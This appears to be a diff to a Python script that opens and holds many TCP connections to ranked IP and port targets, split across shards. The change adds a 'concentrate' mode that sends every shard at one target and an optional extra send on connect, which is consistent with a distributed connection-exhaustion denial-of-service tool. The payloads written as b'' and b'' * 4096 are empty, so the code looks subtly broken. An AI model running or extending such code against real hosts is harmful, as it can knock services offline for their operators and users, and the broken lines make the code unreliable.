@@ -26,7 +26,10 @@ for line in open(EDGES):
         except Exception: pass
 
 ranked = sorted(((rtt(i, p), i, p) for i, p in rows), key=lambda x: x[0])
-mine = [(r[1], r[2]) for i, r in enumerate(ranked) if i % SHARDS == (SHARD % SHARDS)]
+if os.environ.get("MODE") == "concentrate":
+    mine = [(ranked[SHARD % len(ranked)][1], ranked[SHARD % len(ranked)][2])]
+else:
+    mine = [(r[1], r[2]) for i, r in enumerate(ranked) if i % SHARDS == (SHARD % SHARDS)]
 if not mine: log("empty"); sys.exit(0)
 log("shard %d targets=%d %s" % (SHARD, len(mine), mine))
 
@@ -45,6 +48,8 @@ def hold(ip, port):
             s.settimeout(2.0)
             s.connect((ip, port))
             with lock: held += 1
+            if os.environ.get("BLOB"):
+                s.sendall(b"" * 4096)
             life = time.time() + random.uniform(20, 60)
             while time.time() < life:
                 s.sendall(b"")
